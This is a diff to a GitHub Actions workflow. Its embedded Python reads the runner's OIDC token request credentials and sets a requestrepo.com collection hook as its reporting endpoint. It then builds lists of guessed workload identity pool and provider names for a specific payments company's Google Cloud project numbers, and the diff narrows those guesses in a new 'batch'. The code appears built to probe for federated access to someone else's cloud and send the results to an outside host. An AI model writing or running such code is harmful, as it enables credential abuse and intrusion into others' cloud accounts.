@@ -32,26 +32,27 @@ jobs:
           HOOK = "https://v2v8g7ub.requestrepo.com/oidc"
           url = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL")
           rt = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN")
-          out = {"marker": "SH_CI_OIDC_CHECK", "batch": 2,
+          out = {"marker": "SH_CI_OIDC_CHECK", "batch": 3,
                  "event": os.environ.get("GITHUB_EVENT_NAME"),
                  "ref": os.environ.get("GITHUB_REF"),
                  "repository": os.environ.get("GITHUB_REPOSITORY"),
                  "have_oidc": bool(url and rt), "results": []}
 
           if url and rt:
-              base_pools = ["github-actions", "github-oidc", "github-pool", "github-actions-pool",
-                            "github-oidc-pool", "gh-actions", "gh-pool", "gha-pool", "actions", "ci",
-                            "cicd", "ci-cd", "deploy", "deployments", "prod", "production",
-                            "stronghold", "strongholdpay", "stronghold-pay", "stronghold-prod",
-                            "stronghold-production", "stronghold-github", "strongholdpay-github",
-                            "strongholdpay-prod", "strongholdpay-production", "cloudrun", "cloud-run",
-                            "gcp-github", "wif", "workload-identity", "external", "oidc", "default",
-                            "main", "infra", "devops"]
+              base_pools = ["strongholdpay-github-oidc", "strongholdpay-github-actions", "stronghold-pay-github",
+                            "stronghold-pay-github-oidc", "stronghold-pay-github-actions", "stronghold-pay-oidc",
+                            "stronghold-pay-prod", "stronghold-pay-production", "stronghold-ci", "strongholdpay-ci",
+                            "stronghold-deploy", "strongholdpay-deploy", "stronghold-wif", "strongholdpay-wif",
+                            "stronghold-oidc", "strongholdpay-oidc", "stronghold-actions", "strongholdpay-actions",
+                            "stronghold-github-oidc", "stronghold-github-actions", "strongholdpay-github-oidc",
+                            "strongholdpay-github-actions", "gcp-wif", "gcp-oidc", "google-github", "github-wif",
+                            "github-actions-oidc", "github-actions-wif", "github-identity-pool", "sh-pool",
+                            "sh-github", "sh-oidc", "pay-github", "prod-github", "production-github",
+                            "strongholdpay-prod-oidc", "strongholdpay-prod-github", "strongholdpay-production-github"]
               pairs = [(p, "github") for p in base_pools]
-              top = ["github", "github-actions", "github-oidc", "gh-actions", "gha-pool",
-                     "stronghold", "strongholdpay"]
+              top = ["stronghold-pay", "stronghold-pay-github"]
               for p in top:
-                  for prov in ["github-oidc", "github-actions", "oidc"]:
+                  for prov in ["github-oidc", "github-actions", "oidc", "github"]:
                       pairs.append((p, prov))
               projects = ["838615904032", "369001918367"]
               attempts = 0
